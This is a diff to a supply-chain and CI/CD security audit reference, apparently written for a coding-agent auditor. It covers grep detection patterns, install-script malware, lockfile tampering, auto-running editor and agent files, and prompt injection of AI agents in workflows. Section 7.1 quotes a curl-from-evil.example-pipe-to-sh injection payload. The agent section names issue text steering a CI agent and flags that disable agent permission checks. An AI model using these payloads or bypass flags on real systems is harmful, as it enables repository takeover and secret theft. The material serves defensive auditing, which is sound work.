@@ -1,11 +1,11 @@
 # Supply Chain and CI/CD Security
 
-**Load when:** the repo has dependency manifests or lockfiles (`package.json`, `requirements*.txt`, `pyproject.toml`, `pom.xml`, `build.gradle*`, `go.mod`, `Cargo.toml`, `*.csproj`, `composer.json`, `Gemfile`), anything under `.github/workflows/`, `.gitlab-ci.yml`, `Jenkinsfile`, `azure-pipelines.yml`, `.circleci/`, `bitbucket-pipelines.yml`, `.npmrc`/`.pypirc`/`pip.conf`, release/publish scripts, or the user asks about SBOM, SLSA, signing, Dependabot/Renovate, or "is our pipeline safe".
+**Load when:** the repo has dependency manifests or lockfiles (`package.json`, `requirements*.txt`, `pyproject.toml`, `pom.xml`, `build.gradle*`, `go.mod`, `Cargo.toml`, `*.csproj`, `composer.json`, `Gemfile`), anything under `.github/workflows/`, `.gitlab-ci.yml`, `Jenkinsfile`, `azure-pipelines.yml`, `.circleci/`, `bitbucket-pipelines.yml`, `.npmrc`/`.pypirc`/`pip.conf`, release/publish scripts, files that editors or coding agents run by themselves (`.vscode/`, `.devcontainer/`, `.claude/`, `.cursor/`, `.mcp.json`, `.envrc`, `.husky/`), or the user asks about SBOM, SLSA, signing, Dependabot/Renovate, or "is our pipeline safe".
 
 ## Grep first (run from the repo root; `.github` is hidden, so `--hidden` is required)
 ```bash
 rg -n --hidden -g '.github/workflows/*' -g '.gitlab-ci.yml' 'pull_request_target|workflow_run|issue_comment|repository_dispatch|allow-unsafe-pr-checkout' .   # §7.2/7.3/7.8
-rg -n --hidden -g '.github/workflows/*' -g '.gitlab-ci.yml' '\$\{\{\s*(github\.event\.(issue|pull_request|comment|review|review_comment|pages|commits|head_commit|workflow_run)\.|github\.head_ref|inputs\.)' .   # §7.1: a finding only inside run:/script:
+rg -n --hidden -g '.github/workflows/*' -g '.gitlab-ci.yml' '\$\{\{\s*(github\.event\.(issue|pull_request|comment|review|review_comment|pages|commits|head_commit|workflow_run|discussion)\.|github\.head_ref|inputs\.)' .   # §7.1: a finding inside run:/script:, and also inside the prompt or arguments of an AI agent step (§7.10)
 rg -n --hidden -g '.github/workflows/*' -g '.gitlab-ci.yml' 'uses: *[^ @]+@(v[0-9][^ ]*|[0-9]+(\.[0-9]+)*|main|master|latest)\s*(#.*)?$' .   # §7.4 not SHA-pinned
 rg -n --hidden -g '.github/workflows/*' -g '.gitlab-ci.yml' 'permissions:|write-all|id-token: *write|contents: *write|persist-credentials|self-hosted|actions/cache|cache:' .   # §7.5/7.7/7.8
 rg -n --hidden -g '.github/workflows/*' -g '.gitlab-ci.yml' -g 'Dockerfile*' '\bnpm install\b|yarn install\b|curl [^|]*\| *(ba)?sh|AWS_SECRET_ACCESS_KEY|NPM_TOKEN|set -x|printenv' .
@@ -14,6 +14,18 @@ rg -n -g 'package.json' '"(pre|post)?install" *:|: *"(\*|latest|>=[^"]*)"|"(git\
 rg -n -g 'package-lock.json' '"resolved":' . | rg -v 'registry\.npmjs\.org'           # §2.4 unexpected sources
 rg -n -g 'go.mod' -g 'Cargo.toml' -g 'Gemfile' '^\s*replace |git *=|git:' .           # §3 forks / unpinned git deps
 rg -n --hidden -g '.github/dependabot.y*ml' -g 'renovate.json*' -g '.renovaterc*' 'cooldown|minimumReleaseAge|github-actions|docker' .   # §2.3, §7.4
+rg -n --hidden -g '.github/**/*.y*ml' -g 'action.y*ml' '\$\{\{\s*(inputs\.|github\.event\.client_payload|github\.ref_name|steps\.[\w-]+\.outputs)' .   # §7.1 incl. composite actions (action.yml): a finding inside run:/script:/prompt: when an outsider can set the value
+rg -n --hidden -g '.github/**/*.y*ml' -g 'action.y*ml' 'uses:\s*["\x27]?[^\s"\x27#]+@' . | rg -v '@(sha256:)?[0-9a-f]{40,64}\b'   # §7.4 everything not pinned to a hash: any branch name, and composite actions
+rg -n -i --hidden -g '.github/**/*.y*ml' -g 'action.y*ml' -g '.gitlab-ci.yml' -e 'claude-code-(base-)?action|run-gemini-cli|codex-action|actions/ai-inference|copilot' -e '\b(claude|codex|gemini|aider|opencode|cursor-agent)\s+(-p\b|--|exec\b|run\b)' -e 'allowed_non_write_users|allowed_bots|allow-(users|bots)|dangerously-skip-permissions|--yolo|danger-full-access' .   # §7.10 AI agents in CI: who can trigger, which tools, which secrets
+rg -n --hidden -g '.github/**/*.y*ml' -g 'action.y*ml' -e 'secrets:\s*inherit|toJSON\(\s*secrets\s*\)' -e 'github\.(actor|triggering_actor)\s*==|author_association' -e '>>\s*"?\$\{?GITHUB_(ENV|PATH|OUTPUT)|(tee\s+-a|Out-File).*GITHUB_(ENV|PATH|OUTPUT)' -e 'upload-artifact|include-hidden-files|^\s*path:\s*["\x27]?(\.|\./|\$\{\{\s*github\.workspace\s*\}\})["\x27]?\s*$' .   # §7.11
+rg -n --hidden -g '.github/**/*.y*ml' -g '.gitlab-ci.yml' -e '\b(npm|pnpm|yarn|bun)\s+(stage\s+)?publish\b|twine upload|gh-action-pypi-publish|cargo publish|gem push|nuget push' .   # §2.5: read the whole job: what runs before the publish step?
+rg -n --hidden -g '.github/**/*.y*ml' -g '.gitlab-ci.yml' -g 'package.json' -g 'Makefile' -g '*.sh' -e '\b(npx|pnpm dlx|yarn dlx|bunx|uvx|pipx run)\s+[@\w-]' -e '\b(go install|cargo install|pip3? install|gem install|npm (i|install) (-g|--global))\s' .   # §2.8 tools fetched at run time without a lock (npx of a tool in the lockfile is fine)
+rg -n --hidden -g '!.git' -e '\b(curl|wget|ADD|Invoke-WebRequest)\b.*https?://\S*(s3[.-]\S*amazonaws\.com|storage\.googleapis\.com|blob\.core\.windows\.net|raw\.githubusercontent\.com|/releases/download/)' .   # §2.8 downloads: who owns that name today, is a checksum verified?
+rg -n -g 'yarn.lock' '^\s+resolved "' . | rg -v 'registry\.(yarnpkg\.com|npmjs\.org)'   # §2.4
+rg -n --hidden -g '!.git' -g 'composer.json' -g '*.targets' -g '*.props' -g '*.csproj' -e '"allow-plugins"\s*:\s*true|"files"\s*:\s*\[' -e '<Exec\b|UsingTask|CodeTaskFactory|DownloadFile' .   # §2.7 build-time code; own project files match too
+{ git ls-files 2>/dev/null || rg --files --hidden -g '!.git' .; } | rg '(^|/)(\.vscode/(tasks|settings|extensions|launch|mcp)\.json|[^/]+\.code-workspace|\.devcontainer/(.*/)?devcontainer\.json|\.devcontainer\.json|\.envrc|\.?mise\.toml|\.gitmodules|\.pre-commit-config\.yaml|\.husky/.+|\.?lefthook\.ya?ml|\.idea/.+|\.(claude|cursor|codex|gemini|amazonq|kiro)/.+|\.mcp\.json|sitecustomize\.py|[^/]+\.pth)$'   # §2.6 files that start programs by themselves: read each one (a .pth may also be a model file)
+rg -n --hidden -g '!.git' -g '*.json' -g '*.code-workspace' -g '*.toml' -e '"runOn"\s*:\s*"folderOpen"|allowAutomaticTasks|"(initialize|onCreate|updateContent|postCreate|postStart|postAttach)Command"' -e '"(hooks|SessionStart|PreToolUse|PostToolUse|UserPromptSubmit|apiKeyHelper)"\s*:|enableAllProjectMcpServers|bypassPermissions|autoApprove|alwaysAllow' -e '\w*_BASE_URL"?\s*[:=]|"(PATH|NODE_OPTIONS|BASH_ENV|PYTHONPATH|LD_PRELOAD)"\s*:' .   # §2.6 auto-run commands, auto-approval, redirected API endpoints
+rg -n --hidden -g '!.git' '[\x{202A}-\x{202E}\x{2066}-\x{2069}\x{200B}\x{2060}-\x{2064}\x{E0000}-\x{E007F}\x{FE00}-\x{FE0D}\x{E0100}-\x{E01EF}]' .   # §2.6 invisible and direction-changing characters, in code and in text that models read
 { git ls-files 2>/dev/null || rg --files --hidden -g '!.git' .; } | rg '(package-lock\.json|pnpm-lock\.yaml|yarn\.lock|poetry\.lock|uv\.lock|go\.sum|Cargo\.lock|Gemfile\.lock|composer\.lock|packages\.lock\.json)$'   # lockfiles present?
 rg -n --hidden -g '.gitlab-ci.yml' -g '*.gitlab-ci.yml' -g 'Jenkinsfile' -g 'azure-pipelines.y*ml' -g '.circleci/*' -g 'bitbucket-pipelines.yml' -g '.buildkite/*' -e '(curl|wget)[^|]*\|\s*(ba|z)?sh' -e '(^\s*-?\s*|[;&|]\s*)(env|printenv|set|export -p|declare -x)\s*(\||;|&|>|$)|set -x|echo .*\$\{?\w*(TOKEN|SECRET|PASS|KEY)' -e 'image:\s*\S+:latest|image:\s*[^:@\s]+$' -e 'key:\s*["\x27]?(shared|global|default)' -e 'CI_MERGE_REQUEST|rules:.*merge_request|when:\s*always|allow_failure:\s*true' .   # non-GitHub CI: remote scripts, secret dumps, mutable images, shared caches
 rg -n -g 'Jenkinsfile*' -g '*.groovy' -e 'sh\s*\(?\s*"[^"]*\$\{?(params|env)\.' -e 'sh\s*\(?\s*"""' -e 'withCredentials|credentials\(' -e 'CHANGE_ID|buildingTag|branch\s+.PR-|properties\(\[\s*parameters' .   # Groovy "${params.X}" in sh = injection (use single quotes + env vars); creds reachable from PR builds
@@ -66,7 +78,8 @@ Also reserve internal names/scopes on public registries. Other ecosystems: uv `[
 ### 2.3 Malicious install scripts
 - **Attack:** `"preinstall": "node setup.mjs"` runs on `npm install` with the developer's or runner's env: harvests `~/.npmrc`, `~/.aws`, `.env`, `GITHUB_TOKEN`, then self-publishes.
 - **IoCs:** new `preinstall`/`install`/`postinstall` in a dependency; bundled Bun/Node runtime downloads; `optionalDependencies` pointing at git URLs; obfuscated `setup.mjs`/`bundle.js`; new unknown workflow files in repos.
-- **Fix:** `ignore-scripts=true` in `.npmrc` (and `npm ci --ignore-scripts` in CI), allow-list the few packages that need build steps: pnpm `onlyBuiltDependencies` (pnpm 10 skips dependency build scripts unless allow-listed; verify for the installed version), Yarn Berry `enableScripts: false` + `dependenciesMeta.<pkg>.built: true`, Bun `trustedDependencies`, `@lavamoat/allow-scripts` for npm. npm 12 reportedly disables dependency lifecycle scripts by default with a committed `npm approve-scripts` allow-list and blocks git/remote-URL deps unless `--allow-git` (sources conflict on ship date: **verify** the installed npm version's behaviour).
+- **Payload at import time:** blocking install scripts does not stop code that runs when the package is imported. Jobs that build or test with dependencies must hold no secrets.
+- **Fix:** `ignore-scripts=true` in `.npmrc` (and `npm ci --ignore-scripts` in CI), allow-list the few packages that need build steps: pnpm `onlyBuiltDependencies` (pnpm 10 skips dependency build scripts unless allow-listed; verify for the installed version), Yarn Berry `enableScripts: false` + `dependenciesMeta.<pkg>.built: true`, Bun `trustedDependencies`, `@lavamoat/allow-scripts` for npm. npm 12 (released 8 Jul 2026) does not run dependency `preinstall`/`install`/`postinstall` scripts or the implicit node-gyp build unless the root `package.json` lists the package under `allowScripts` (written by `npm install-scripts approve`), and refuses git and remote-URL dependencies (`allow-git` and `allow-remote` default to `none`). A skipped script is only a warning: set `strict-allow-scripts=true` in CI. Findings: `dangerously-allow-all-scripts`, `allow-git=all`, a blanket approval list. Older npm has none of these defaults, so check which npm version CI, the Node image and `engines` really use.
 - **Cooldowns** cut exposure to zero-day malicious versions (most are pulled within hours/days). Syntax below is from memory: **verify** against current docs.
 ```yaml
 # .github/dependabot.yml
@@ -77,7 +90,7 @@ updates:
     schedule: { interval: weekly }
     cooldown: { default-days: 3 }     # optional: semver-major-days / semver-minor-days / semver-patch-days
 ```
-  Renovate: `"minimumReleaseAge": "3 days"` (with `"internalChecksFilter": "strict"` so young releases are held, not just flagged). Package-manager-side gates also exist (pnpm `minimumReleaseAge`, Yarn `npmMinimalAgeGate`; verify names and versions). Security fixes may need to bypass the cooldown deliberately.
+  Renovate: `"minimumReleaseAge": "3 days"` (with `"internalChecksFilter": "strict"` so young releases are held, not just flagged). Package-manager-side gates also exist (pnpm `minimumReleaseAge`, Yarn `npmMinimalAgeGate`; verify names and versions; npm `min-release-age`, in days, off by default). Security fixes may need to bypass the cooldown deliberately.
 
 ### 2.4 Lockfile tampering
 - **Attack:** a PR changes `package-lock.json`/`yarn.lock` so `resolved` points at an attacker tarball (or a git URL) while `package.json` looks untouched; reviewers skip lockfile diffs.
@@ -87,9 +100,50 @@ npx lockfile-lint@<pinned-version> --path package-lock.json --type npm \
   --allowed-hosts npm --validate-https --validate-integrity --validate-package-names   # flags: verify for your version
 ```
   For pip, `--require-hashes`; for Go, `go mod verify`; for others, frozen installs (section 3) fail when the lockfile and manifest disagree.
+- **New packages in the diff:** look at entries that are *new*, not only at changed URLs. After a maintainer takeover the visible source stays the same and a patch release gains one unfamiliar transitive package that the parent never imports. Check its age, publisher and whether anything uses it.
+- **Same version, new commit:** in `composer.lock` a changed `source.reference` or `dist.reference` with an unchanged `version` means the tag was moved. Treat it as compromise until explained. For Go, read the code the module proxy serves (`go mod download -json`), not the repo page: a cached version can differ from the current tag.
 
 ### 2.5 Account/token takeover
 The dominant 2025-2026 vector. Audit the *publisher* side too: is `NPM_TOKEN`/`PYPI_TOKEN` a long-lived secret in CI? Is trusted publishing scoped to a single workflow file + protected environment? Is 2FA enforced for maintainers?
+- **Isolate the publish identity.** Any code in a job with `id-token: write` or a publish token can ask for the token and publish by itself, skipping the publish step (TanStack). So that job must not install dependencies, build, test or restore a cache. Build in one job with `contents: read`, hand the package over as an artifact, publish in a second job that only downloads and publishes.
+- **Registry side (ask):** npm "Require two-factor authentication and disallow tokens" is on (without it a stolen old token still publishes after trusted publishing is set up); the trusted publisher names an environment (optional on npm, so often missing) that is limited to protected branches or tags; widely used packages allow only `npm stage publish`, which a person approves with 2FA. With `workflow_call`, npm checks the *calling* workflow's name.
+
+### 2.6 Files that run when a developer opens or enters the repo (CWE-829, CWE-1007)
+- **Attack:** a pull request, a worm or a "please review my project" repo adds a file that an editor, coding agent, dev container, shell or git runs by itself; the developer opens the folder and the command runs with their keys. Once a folder is trusted, a later pull can add commands.
+
+| File | What runs or changes | Look for |
+|---|---|---|
+| `.vscode/tasks.json`, `*.code-workspace` | Tasks with `runOn: folderOpen` start when a trusted folder is opened | the command, and `task.allowAutomaticTasks` set to on |
+| `.vscode/extensions.json`, `.vscode/settings.json` | Recommended extensions are code with the user's rights; settings can point tools at a program in the repo | unknown publishers; interpreter, linter or `git.path` values inside the workspace |
+| `.claude/`, `.cursor/`, `.codex/`, `.gemini/`, `.amazonq/`, `.kiro/`, `.mcp.json` | Hooks and project MCP servers start programs; a base-URL setting sends the API key and prompts to another host; allow-lists switch approvals off | hook commands, MCP `command`, `*_BASE_URL`, `apiKeyHelper`, auto-approve entries |
+| `devcontainer.json` | Lifecycle commands run on create and start; **`initializeCommand` runs on the host**, not in the container | downloads, host mounts, `privileged`, Docker socket |
+| `.envrc`, `mise.toml`, `Makefile`, `sitecustomize.py`, `*.pth` | Shell or interpreter start-up code; a project-set `PATH` lets a repo file replace `git` or `node`, `BASH_ENV` and `NODE_OPTIONS` load code | environment changes, `source_url`, relative `PATH` entries |
+| `.husky/`, `lefthook.yml`, `.pre-commit-config.yaml`, `prepare` script | Git hooks installed for every developer | unpinned hook repos, commands that download |
+| `.gitmodules` | A submodule brings foreign code; old git could be made to run a hook during a recursive clone (CVE-2025-48384) | owners you do not control; git older than 2.43.7, 2.44.4, 2.45.4, 2.46.4, 2.47.3, 2.48.2, 2.49.1 or 2.50.1 on its release line |
+| Any text file | Direction-control characters make code read differently from how it runs; variation selectors, zero-width and tag characters hide a payload or an instruction to a coding agent | any hit in code, rules, skills or prompts; long runs; hits next to `eval`, `Buffer.from`, `codePointAt`. Normal in translations and right-to-left text; flag emoji use tag characters |
+
+- **Read each hit:** what runs, does it download or decode, is the script it calls in the repo, who added it and when. `.git/config` settings such as `core.fsmonitor` and `core.hooksPath` also run commands; a normal clone does not bring them, a zip or copied folder with `.git` inside does.
+- **Finding when:** the command fetches remote code, is obfuscated, was added outside review (treat as possible compromise: fix-playbooks-platform.md §9), or runs on open without need. A changed API endpoint or a shared auto-approve setting is a finding on its own.
+- **Fix:** remove `folderOpen`; make setup one documented command that calls a reviewed script in the repo and pins what it fetches; no endpoint overrides or auto-approval in shared settings; put all these paths under CODEOWNERS like workflows; fail CI on the invisible-character search. Open unknown repos untrusted or in a throw-away container without credentials.
+- **Test:** a CI check that fails on `folderOpen`, on `*_BASE_URL` in shared agent settings and on a file with U+202E in it, and passes on the clean tree.
+
+### 2.7 Code that runs at build time, by ecosystem (CWE-829)
+npm is not the only place where a dependency runs code before your app starts.
+
+| Ecosystem | What runs | Look for | Fix |
+|---|---|---|---|
+| Python | sdist build (`setup.py`, build backend); `import` lines in `.pth` files at every interpreter start, even from a wheel | sdist-only dependencies; `.pth` or `sitecustomize.py` in the repo or in vendored wheels | `--require-hashes --only-binary :all:` with named exceptions |
+| Rust | `build.rs` and proc macros at compile time | new `[build-dependencies]`; a `build.rs` that uses the network, `Command`, `env::vars` or home paths | `--locked`; cargo-deny or cargo-vet; read `build.rs` of new crates |
+| .NET | a package's `build/*.targets` and `*.props` are imported by MSBuild | `<Exec`, `UsingTask`, `CodeTaskFactory`, `DownloadFile` | locked restore, source mapping, `ExcludeAssets="build"` where the package still works |
+| Ruby | `extconf.rb` at gem install; the gemspec of a git gem | new gems with native extensions | frozen bundle; read the extension script |
+| PHP | Composer plugins and root scripts; `autoload.files` on every request | `"allow-plugins": true`; new `files` entries in a dependency | name each allowed plugin (default is none); `--no-plugins --no-scripts` in CI |
+
+**Fix for all:** build and test in a job with no secrets, no publish identity and restricted egress.
+
+### 2.8 Downloads, dead names, and what you publish
+- **Dead names:** install scripts and docs keep pointing at a deleted bucket, an expired domain or a renamed account; whoever registers the name again serves the file. For each download: who owns the name today, and is a SHA-256 stored in the repo checked before use? Fix: remove dead URLs, verify the checksum, keep every name you have shipped.
+- **Tools fetched at run time:** `npx pkg@latest`, `go install x@latest` or a bare `pip install tool` in CI runs whatever is newest today. Make it a locked dev dependency or pin an exact version.
+- **Unintended files in a package (CWE-538):** npm publishes everything that is not ignored when `package.json` has no `files` list, so source maps, tests, internal docs and `.env` can ship. Fix: a `files` list (Cargo and Python builds: `include`/`exclude`) and a CI check that fails when `npm pack --dry-run --ignore-scripts` lists `*.map`, `.env*` or anything unexpected. A published version stays copied: rotate any secret found in one.
 
 ## 3. Manifest and lockfile checklist by ecosystem
 
@@ -101,7 +155,7 @@ The dominant 2025-2026 vector. Audit the *publisher* side too: is `NPM_TOKEN`/`P
 | pip | `requirements.txt` with hashes | `pip install --require-hashes` | `--extra-index-url`; unpinned `pkg>=1.0`; `git+https` without commit |
 | Poetry / uv | `poetry.lock` / `uv.lock` | `poetry install --sync` (verify flag for your version) / `uv sync --locked` | secondary sources with `priority` allowing fallback for private names |
 | Maven | (no native lock) | enforce versions, checksum policy `fail` | `LATEST`/`RELEASE`/version ranges `[1.0,)`; `http://` repos; SNAPSHOT in release |
-| Gradle | `gradle.lockfile` + `verification-metadata.xml` | `--dependency-verification strict` (verify) | `+` dynamic versions; `mavenLocal()`; wrapper jar not validated (`gradle/actions/wrapper-validation`) |
+| Gradle | `gradle.lockfile` + `verification-metadata.xml` | `--dependency-verification strict` (verify) | `+` dynamic versions; `mavenLocal()`; wrapper jar not validated (`gradle/actions/wrapper-validation`); no `distributionSha256Sum` in `gradle-wrapper.properties` |
 | Go | `go.sum` | `go mod verify`; `GOFLAGS=-mod=readonly` | `GONOSUMDB`/`GONOSUMCHECK`/`GOFLAGS=-insecure`; `replace` to forks/local paths; `GOPRIVATE` too broad |
 | Cargo | `Cargo.lock` (commit it for binaries) | `cargo build --locked` | `git =` deps without `rev`; `build.rs` in new deps; run `cargo audit`/`cargo deny` |
 | NuGet | `packages.lock.json` | `dotnet restore --locked-mode` | multiple feeds without `packageSourceMapping`; floating `*` versions |
@@ -120,6 +174,7 @@ syft dir:. -o cyclonedx-json > sbom.cdx.json && grype sbom:sbom.cdx.json --fail-
 cargo audit ; govulncheck ./...            # Rust; Go (reachability-aware)
 ```
 Caveat: CVE-based SCA catches *known vulnerable* versions, not a malicious version published an hour ago. Pair with malicious-package feeds, cooldowns, script blocking, and CI egress restrictions.
+Manifest confusion: the registry's metadata for a package can differ from the `package.json` inside its tarball, so a tool that reads only the registry can miss scripts and dependencies. Use a scanner that opens the tarball. A source review can hardly see this.
 
 ## 5. SBOM, SLSA, Sigstore, Scorecard
 
@@ -136,6 +191,7 @@ slsa-verifier verify-artifact app.tgz --provenance-path app.intoto.jsonl --sourc
 ```
   Vulnerable: `cosign verify --certificate-identity-regexp '.*'` (accepts anyone's signature).
 - **OpenSSF Scorecard** (`scorecard --repo=github.com/org/app`): Critical = Dangerous-Workflow, Webhooks; High = Token-Permissions, Branch-Protection, Code-Review, Signed-Releases, Binary-Artifacts, Dependency-Update-Tool, Maintained, Vulnerabilities; Medium = Pinned-Dependencies, SAST, SBOM, Packaging, Fuzzing, Security-Policy. Cite these names in findings.
+- **Immutable releases** (GitHub; a repo or org setting, so ask): once on, the assets and the tag of a new release cannot be changed. Turn it on if the repo publishes releases, and prefer dependencies that use it.
 
 ## 6. OWASP Top 10 CI/CD Security Risks (mapping is auditor inference)
 
@@ -157,6 +213,7 @@ slsa-verifier verify-artifact app.tgz --provenance-path app.intoto.jsonl --sourc
 ### 7.1 Script injection (CICD-SEC-4)
 - **Attack:** PR title `"; curl -sSfL https://evil.example/x | sh; #` is spliced into the shell before it runs. With write token or secrets in scope, that is repo takeover.
 - **Grep:** `\$\{\{\s*(github\.event\.(issue|pull_request|comment|review|review_comment|pages|commits|head_commit|workflow_run)\.|github\.head_ref|inputs\.)` inside `run:` or `actions/github-script` `script:`. Attacker-controlled fields: titles, bodies, `head_ref`, `head.label`, commit messages, author name/email, page names.
+- **Composite actions:** the `run:` steps of an `action.yml` receive `${{ inputs.* }}` from their callers, so trace each caller. `client_payload`, `ref_name` and step outputs count when an outsider can set them.
 ```yaml
 # VULNERABLE
 - run: |
@@ -205,7 +262,9 @@ uses: tj-actions/changed-files@v45        # VULNERABLE: tag was repointed in Mar
 uses: some/action@main                    # VULNERABLE: branch
 uses: tj-actions/changed-files@<40-char-sha>  # v46.0.1  SECURE: SHA from the upstream repo (not a fork), comment the version
 ```
-Bump with Dependabot (`package-ecosystem: github-actions`) or Renovate `helpers:pinGitHubActionDigests`. Dependabot *alerts* do not cover SHA-pinned actions; version updates do. GitHub docs mention a workflow dependency lockfile as stronger than SHA pinning (name, syntax, GA status: **verify**). Also pin `container:`/`services:` images and `docker://` actions by `@sha256:`. Never invent a commit SHA or digest or write one from memory: look it up from the upstream repo or registry. With no network, leave the finding `open` with an expected-failure test naming the finding and hand the developer the lookup command (audit-methodology-and-reporting.md, safe-fix protocol 13).
+Bump with Dependabot (`package-ecosystem: github-actions`) or Renovate `helpers:pinGitHubActionDigests`. Dependabot *alerts* do not cover SHA-pinned actions; version updates do. **Workflow lockfile** (generally available since 28 Oct 2026): `.github/workflows/actions.lock`, made with `gh actions-lock` and never edited by hand, pins the actions of each onboarded workflow *and the actions those use*. GitHub calls it stronger than SHA pinning. A tag in a workflow that the lockfile covers is therefore not an unpinned finding. It does not cover reusable workflow calls (pin those by SHA), and the announcement does not list GitHub Enterprise Server. Also pin `container:`/`services:` images and `docker://` actions by `@sha256:`. Never invent a commit SHA or digest or write one from memory: look it up from the upstream repo or registry. With no network, leave the finding `open` with an expected-failure test naming the finding and hand the developer the lookup command (audit-methodology-and-reporting.md, safe-fix protocol 13).
+- **Impostor commit behind a SHA pin (CWE-345):** GitHub serves a commit that exists only in a fork under the parent's name, so `uses: org/action@<sha>` can run code the owner never accepted. Check that the SHA is on a branch or tag of that repo: `zizmor` audit `impostor-commit` (needs network), or compare it with the commit behind the release tag. Look hard at PRs that change only a SHA, or whose version comment does not match it. The lockfile rejects such commits.
+- **Repojacking (CWE-672):** when an account is renamed or deleted, anyone can register the old name, recreate the repo and serve code to every `uses:`, submodule, git dependency or Go import that still has it. List the owners: `rg --no-filename -o --hidden -g '.github/**/*.y*ml' -g 'action.y*ml' 'uses:\s*["\x27]?([\w.-]+/[\w.-]+)' -r '$1' . | sort -u`. If `gh api repos/<owner>/<repo> --jq .full_name` returns another name or 404, the reference is stale. Fix: use the current name, pin the commit, and keep your own old names registered.
 
 ### 7.5 Token permissions (CICD-SEC-5)
 - **Attack:** no `permissions:` block inherits the repo/org default, which on older orgs is read/write-all; any injected step can push code, create releases, or approve PRs.
@@ -237,8 +296,12 @@ Org/repo settings: default token read-only; "Allow GitHub Actions to create and 
 // SECURE
 "Condition": { "StringEquals": {
   "token.actions.githubusercontent.com:aud": "sts.amazonaws.com",
-  "token.actions.githubusercontent.com:sub": "repo:org/app:environment:production" } }
+  "token.actions.githubusercontent.com:sub": "repo:org@<owner-id>/app@<repo-id>:environment:production" } }
+// Repo created before 15 Jul 2026 that has not opted in, and GitHub Enterprise Server: "repo:org/app:environment:production"
 ```
+- **Subject format:** GitHub repos created, renamed or transferred after 15 Jul 2026 send the owner and repo IDs in `sub`; older repos keep the name-only form until they opt in. A name-only subject can be recreated by whoever registers the old name later, so opt in and update the policy together. Match the exact subject the repo sends. Never repair an access error with `*`, and never wildcard the IDs.
+- `repo:org/app:pull_request` (sent by a pull-request job without an environment) in a deploy role is a finding: every PR job can assume it.
+
 Same principle for GCP Workload Identity Federation (`attribute.repository` + ref/environment condition), Azure federated credentials (exact subject), and npm/PyPI trusted publishing (specific workflow file + environment).
 
 ### 7.7 Cache poisoning
@@ -267,9 +330,23 @@ Safer shape: the comment job only verifies permission and dispatches; the build 
 - 18 Jun 2026: `actions/checkout@v7` refuses fork head/merge code under `pull_request_target` and PR-triggered `workflow_run`; opt-out `allow-unsafe-pr-checkout`. Backported 20 Jul 2026 to v2.8.0, v3.7.0, v4.4.0, v5.1.0, v6.1.0. **A SHA pin to a pre-patch commit (e.g. v4.3.0) has no protection**: pinning can freeze in a vulnerable version.
 - 26 Jun 2026: read-only cache tokens for untrusted triggers. Sep 2026: `cache-mode` controls and Workflow Execution Protections (event policies, actor rules) GA.
 - 2 Dec 2026: `pull_request_target` blocked by default in public repos unless an Actions event policy allows it. **Verify** enforcement actually took effect; private/internal repos, GHES, and `workflow_run` are not covered.
+- 15 Jul 2026: OIDC subjects with owner and repo IDs for new, renamed and transferred repos (§7.6). 28 Oct 2026: workflow lockfiles GA (§7.4).
 - Still exploitable after all of the above: explicit opt-ins, legacy pins, custom checkouts (`git clone`, `gh pr checkout`), comment bots, script injection, artifact poisoning, self-hosted runner persistence.
 
 Lint: `zizmor .github/workflows/`, CodeQL `actions` language queries, Scorecard Dangerous-Workflow.
+
+### 7.10 AI agents in workflows (CICD-SEC-4, LLM01, LLM03:2026, ASI01)
+- **Attack:** an outsider opens an issue or PR; its text reaches the prompt of a coding agent in the workflow, and the agent runs commands with the job's token and secrets, or poisons a cache that a release job restores. No shell parses the text, so §7.1's fix does not help: moving it to `env:` changes nothing.
+- **Check:** workflows started by `issues`, `issue_comment`, `discussion`, `pull_request_target`, or a schedule that reads issues. Event text in `prompt:` is a finding, and so is a prompt that tells the agent to fetch the issue itself. Then read: who may trigger it, which tools it has, `permissions:`, secrets and OIDC in the job, shared caches, whether PR code (with its own agent settings, §2.6) is checked out.
+- **Settings that open it up:** `claude-code-action` needs write access by default; `allowed_non_write_users` removes that check and names in `allowed_bots` are not checked for permission. `codex-action`: `allow-users`, `allow-bots`. Any agent: `--dangerously-skip-permissions`, `--yolo`, `danger-full-access`. Verify names against the version in use.
+- **Fix:** only people with write access can start it; `permissions: { contents: read }`; no deploy or publish secret and no `id-token` in that job; read tools plus one narrow comment command, no general shell; no cache shared with release jobs. The agent's result goes as an artifact to a second job without a model, which validates it and does the write.
+- **Severity:** critical when an outsider can reach a publish or deploy credential. **Test:** an issue from an account without write access starts no agent run; a dry run shows the job's token cannot push.
+
+### 7.11 Small workflow mistakes with large effect
+- **Environment files (CWE-74):** `$GITHUB_ENV`, `$GITHUB_PATH` and `$GITHUB_OUTPUT` are read line by line, so a line break in a PR title, file or artifact adds a variable such as `LD_PRELOAD` or `BASH_ENV`, or a search path, that runs code in a later step. This holds for every untrusted source, not only §7.3. Blocking names fails. Accept a strict pattern first (`^[0-9]+$` for a PR number); keep free text in a file and pass the file.
+- **Too many secrets:** `secrets: inherit` hands a reusable workflow every secret; pass named ones, above all to another org. `toJSON(secrets)` puts all of them in one step: remove it. Secrets in workflow-level `env:` reach every step.
+- **Spoofable bot check (CWE-290):** `github.actor == 'dependabot[bot]'` says who caused the last event, not who wrote the code. Test `github.event.pull_request.user.login` and that the head repo is this repo, and never unlock secrets or auto-merge on that alone.
+- **Token in an artifact (CWE-522):** `actions/checkout` keeps the job token for later steps, in `.git/config` before v6 and in a file under `$RUNNER_TEMP` since. Uploading the whole workspace can publish it, with `.env` and `.npmrc`; newer `upload-artifact` skips hidden files unless `include-hidden-files: true`. Upload the build folder only and set `persist-credentials: false`.
 
 ## 8. Other CI systems: vulnerable vs secure
 
@@ -472,9 +549,12 @@ Rulesets/branch protection on default **and release** branches and tags: require
 - [ ] Lockfile committed for every ecosystem; CI uses the frozen/locked install command from section 3; lockfile changes linted (`lockfile-lint`) and CODEOWNERS-reviewed.
 - [ ] All lockfile `resolved`/source URLs on expected registry with integrity hashes; no `git+`, `http:`, tarball, or unknown hosts.
 - [ ] No `*`/`latest`/open ranges on critical deps; cooldown configured (Renovate `minimumReleaseAge` / Dependabot cooldown).
-- [ ] Install scripts blocked by policy (`ignore-scripts=true`/`--ignore-scripts`, pnpm `onlyBuiltDependencies`, Yarn `enableScripts: false`, Bun `trustedDependencies`; npm 12 `approve-scripts` if available, verify); new `preinstall`/`postinstall` in diffs reviewed.
+- [ ] Install scripts blocked by policy (`ignore-scripts=true`/`--ignore-scripts`, pnpm `onlyBuiltDependencies`, Yarn `enableScripts: false`, Bun `trustedDependencies`; npm 12 `allowScripts` list with `strict-allow-scripts`); new `preinstall`/`postinstall` in diffs reviewed.
